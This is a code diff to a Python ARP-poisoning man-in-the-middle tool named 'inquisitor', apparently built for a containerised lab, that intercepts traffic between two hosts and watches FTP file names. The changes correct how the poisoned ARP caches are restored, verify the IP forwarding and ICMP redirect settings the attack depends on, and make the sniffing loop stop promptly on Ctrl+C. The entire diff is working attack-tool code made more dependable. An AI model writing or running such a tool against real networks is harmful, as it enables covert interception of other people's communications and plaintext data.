@@ -41,6 +41,7 @@ HTYPE_ETHERNET = 1
 
 REPOISON_EVERY = 2.0            # seconds between two rounds of poisoned replies
 RESTORE_ROUNDS = 5             # gratuitous replies sent to undo the poisoning
+STOP_CHECK_EVERY = 0.2         # longest wait before noticing Ctrl+C
 
 FTP_PORT = 21                 # the FTP control channel: plaintext commands
 
@@ -178,12 +179,15 @@ class Poisoner:
                    self.my_mac, self.tgt_ip, self.src_mac, self.src_ip)
 
     def restore(self):
-        """Put the true mappings back, with the real MAC as the sender, so the
-        two hosts can talk directly again."""
+        """Put the true mappings back so the two hosts can talk directly again.
+        The real MAC goes inside the ARP message (that is what the caches
+        read). The Ethernet source stays OUR MAC: if we forged the victims'
+        MACs there, the switch would learn that they live on our port and send
+        their traffic to us, so the restore itself would cut them off."""
         for _ in range(RESTORE_ROUNDS):
-            self._send(self.tgt_mac, self.src_mac,
+            self._send(self.tgt_mac, self.my_mac,
                        self.src_mac, self.src_ip, self.tgt_mac, self.tgt_ip)
-            self._send(self.src_mac, self.tgt_mac,
+            self._send(self.src_mac, self.my_mac,
                        self.tgt_mac, self.tgt_ip, self.src_mac, self.src_ip)
             time.sleep(0.2)
 
@@ -196,27 +200,53 @@ class Forwarding:
     """Enables ip_forward and disables ICMP redirects while the attack runs,
     and restores the previous values on exit. Without forwarding the traffic
     dies at us (a denial of service); with ICMP redirects the kernel would
-    tell the victim to bypass us."""
+    tell the victim to bypass us.
 
-    KNOBS = ("/proc/sys/net/ipv4/ip_forward",
-             "/proc/sys/net/ipv4/conf/all/send_redirects")
+    Inside a container /proc/sys is usually read-only: then the values must
+    come from the container's configuration (docker-compose.yml sets them).
+    Either way, what counts is the value in effect, so it is checked and a
+    wrong one is reported instead of being ignored."""
 
-    def __init__(self):
-        self.saved = {}
+    def __init__(self, iface):
+        base = "/proc/sys/net/ipv4"
+        # send_redirects is on if EITHER "all" or the interface says so
+        self.wanted = {f"{base}/ip_forward": "1",
+                       f"{base}/conf/all/send_redirects": "0",
+                       f"{base}/conf/{iface}/send_redirects": "0"}
+        self.changed = {}
+
+    @staticmethod
+    def _read(knob):
+        try:
+            with open(knob) as f:
+                return f.read().strip()
+        except OSError:
+            return None
 
     def enable(self):
-        for knob in self.KNOBS:
-            want = "1" if knob.endswith("ip_forward") else "0"
+        """Set what we can, then return a warning per value still wrong."""
+        for knob, want in self.wanted.items():
+            old = self._read(knob)
+            if old is None or old == want:
+                continue
             try:
-                with open(knob) as f:
-                    self.saved[knob] = f.read().strip()
                 with open(knob, "w") as f:
                     f.write(want)
+                self.changed[knob] = old
             except OSError:
-                pass            # best effort: keep going even if not allowed
+                pass
+        warnings = []
+        for knob, want in self.wanted.items():
+            now = self._read(knob)
+            if now != want:
+                name = knob.split("/proc/sys/")[1].replace("/", ".")
+                warnings.append(f"{name} is {now}, should be {want} "
+                                "(read-only here: set it in the container "
+                                "configuration)")
+        return warnings
 
     def restore(self):
-        for knob, value in self.saved.items():
+        for knob, value in self.changed.items():
             try:
                 with open(knob, "w") as f:
                     f.write(value)
@@ -335,11 +365,14 @@ class Inquisitor:
                             self.args.tgt_ip, self.args.tgt_mac)
         sniffer = FtpSniffer(self.args.src_ip, self.args.tgt_ip,
                              self.args.verbose)
-        forwarding = Forwarding()
-        forwarding.enable()
+        forwarding = Forwarding(iface)
+        problems = forwarding.enable()
 
         print(f"inquisitor {VERSION.split()[1]} on {iface} "
               f"({mac_str(my_mac)}, {my_ip})")
+        for problem in problems:
+            print(f"inquisitor: warning: {problem}", file=sys.stderr,
+                  flush=True)
         print(f"  poisoning {self.args.src_ip} ({self.args.src_mac}) "
               f"<-> {self.args.tgt_ip} ({self.args.tgt_mac})")
         print("  watching FTP file names" +
@@ -354,8 +387,11 @@ class Inquisitor:
                     if now >= next_poison:
                         poisoner.poison()
                         next_poison = now + REPOISON_EVERY
-                    ready, _, _ = select.select([sniff], [], [],
-                                                max(0.0, next_poison - now))
+                    # short waits: after Ctrl+C, select() resumes on its own
+                    # (PEP 475), so a long timeout would delay the stop
+                    ready, _, _ = select.select(
+                        [sniff], [], [],
+                        min(STOP_CHECK_EVERY, max(0.0, next_poison - now)))
                     if ready:
                         self._drain(sniff, sniffer)
                 except InterruptedError:
